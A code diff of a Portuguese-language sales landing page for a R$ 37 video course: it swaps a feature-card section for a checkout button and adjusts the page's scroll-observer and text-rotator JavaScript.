-        <div class="ico"><svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polygon points="6 3 20 12 6 21 6 3" fill="currentColor" stroke="none"/></svg></div>
-        <h3>O aulão completo</h3>
-        <p>Videoaula gravada na tela do PC, ensinando a fazer do zero até publicar. Assista no seu ritmo e pause para copiar.</p>
-      </article>
-      <article class="get rv d1">
-        <div class="ico"><svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="8" y="2" width="8" height="4" rx="1"/><path d="M16 4h2a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2H6a2 2 0 0 1-2-2V6a2 2 0 0 1 2-2h2"/></svg></div>
-        <h3>Prompts prontos</h3>
-        <p>Os comandos exatos usados no aulão, organizados por seção. Copiar, colar e trocar pelos dados do seu negócio.</p>
-      </article>
-      <article class="get rv d2">
-        <div class="ico"><svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M9 11l3 3L22 4"/><path d="M21 12v7a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h11"/></svg></div>
-        <h3>Checklist de publicação</h3>
-        <p>A lista do que conferir antes de divulgar: botão, celular, domínio e oferta. Para não publicar com erro bobo.</p>
-      </article>
-      <article class="get rv d3">
-        <div class="ico"><svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M3 9h18M9 21V9"/></svg></div>
-        <h3>Modelos de seção</h3>
-        <p>Estruturas de hero, oferta, garantia e FAQ para você reaproveitar em qualquer produto ou serviço que lançar depois.</p>
-      </article>
-    </div>
-  </div>
-</section>
-
+<div class="wrap" style="text-align:center;padding-bottom:8px"><a class="cta rv" href="#checkout">Começar o aulão por R$ 37 <span class="arr">→</span></a><p style="margin-top:14px;opacity:.75">Garantia de 7 dias · acesso imediato</p></div>
 <!-- ============ RAMON ============ -->
 <section class="ramon">
   <div class="wrap">
@@ -1578,20 +1523,17 @@
       }
     });
   }, {threshold:.35});
-  tio.observe(document.querySelector(".terminal"));
+  var _term=document.querySelector(".terminal"); if(_term) tio.observe(_term);
 
   /* rotator: resultados no banner "criada com IA" */
   var rotator = document.getElementById("rotator");
   if(rotator && !reduced){
-    var phrases = ["alcançar mais clientes","vender na internet","comercializar seu infoproduto","impulsionar sua empresa e seu negócio"];
+    var phrases = rotator.querySelectorAll(".rotator");
     var pi = 0;
     setInterval(function(){
-      rotator.classList.add("swap");
-      setTimeout(function(){
-        pi = (pi + 1) % phrases.length;
-        rotator.textContent = phrases[pi];
-        rotator.classList.remove("swap");
-      }, 360);
+      phrases[pi].classList.remove("is-active");
+      pi = (pi + 1) % phrases.length;
+      phrases[pi].classList.add("is-active");
     }, 2700);
   }
 
